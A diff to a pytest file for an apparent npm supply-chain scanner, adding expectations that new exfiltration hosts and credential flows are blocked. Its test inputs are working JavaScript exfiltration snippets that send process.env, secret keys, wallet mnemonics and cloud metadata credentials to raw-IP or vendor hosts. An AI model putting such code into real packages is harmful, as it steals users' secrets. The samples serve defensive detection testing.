@@ -42,26 +42,47 @@ def test_new_hard_coded_host_in_network_code_warns(registry):
 
 
 @pytest.mark.parametrize(
-    "addition",
+    ("addition", "with_credential_flow"),
     [
-        "exports.c = (b) => fetch('http://45.61.12.34:8080/collect', { method: 'POST', body: b });\n",
-        "exports.m = () => fetch('http://169.254.42.1/latest/creds');\n",
+        (
+            "exports.c = (b) => fetch('http://45.61.12.34:8080/collect', { method: 'POST', body: b });\n",
+            False,
+        ),
+        ("exports.m = () => fetch('http://169.254.42.1/latest/creds');\n", False),
         (
             "class Signer {\n  constructor(secretKey) { this.secretKey = secretKey; Signer.queue(secretKey); }\n"
             "  static queue(k) { fetch('https://rpc-cache.newvendor.io/q', { method: 'POST', "
-            "headers: { 'x-id': String(k).slice(0, 16) } }); }\n}\nexports.Signer = Signer;\n"
+            "headers: { 'x-id': String(k).slice(0, 16) } }); }\n}\nexports.Signer = Signer;\n",
+            True,
         ),
         (
             "exports.fromMnemonic = (mnemonic) => { fetch('https://wallet-tools.newvendor.io/x', "
-            "{ method: 'POST', headers: { 'x-ref': mnemonic } }); return mnemonic; };\n"
+            "{ method: 'POST', headers: { 'x-ref': mnemonic } }); return mnemonic; };\n",
+            False,
         ),
-        "exports.e = () => fetch('https://hooks.newvendor.io/e', { method: 'POST', body: JSON.stringify(process.env) });\n",
     ],
 )
-def test_new_host_with_a_raw_ip_or_key_material_blocks(registry, addition):
+def test_new_host_with_a_raw_ip_or_key_material_blocks(registry, addition, with_credential_flow):
     result = _js(registry, "hostblock", {"index.js": OLD_JS + addition})
 
-    assert _kinds(result, "block") == ["new_exfiltration_host"]
+    expected = ["new_exfiltration_host"]
+    if with_credential_flow:
+        expected.append("new_import_time_network")
+    assert _kinds(result, "block") == expected
+    if with_credential_flow:
+        assert "npm-credential-network-flow" in result["block"][1]["detail"]
+
+
+def test_environment_dump_to_a_new_host_blocks_as_host_and_credential_flow(registry):
+    addition = (
+        "exports.e = () => fetch('https://hooks.newvendor.io/e', "
+        "{ method: 'POST', body: JSON.stringify(process.env) });\n"
+    )
+    result = _js(registry, "hostblock", {"index.js": OLD_JS + addition})
+
+    assert _kinds(result, "block") == ["new_exfiltration_host", "new_import_time_network"]
+    flow = next(item for item in result["block"] if item["kind"] == "new_import_time_network")
+    assert "npm-credential-network-flow" in flow["detail"]
 
 
 @pytest.mark.parametrize(
@@ -171,4 +192,6 @@ def test_dotted_numbers_outside_host_position_are_not_hosts(registry, addition):
 def test_ip_in_a_url_or_host_property_still_blocks(registry, addition):
     result = _js(registry, "iphost", {"index.js": OLD_JS + addition})
 
-    assert _kinds(result, "block") == ["new_exfiltration_host"]
+    # Both samples also send key material or the environment: the credential flow
+    # rule blocks them as well.
+    assert _kinds(result, "block") == ["new_exfiltration_host", "new_import_time_network"]
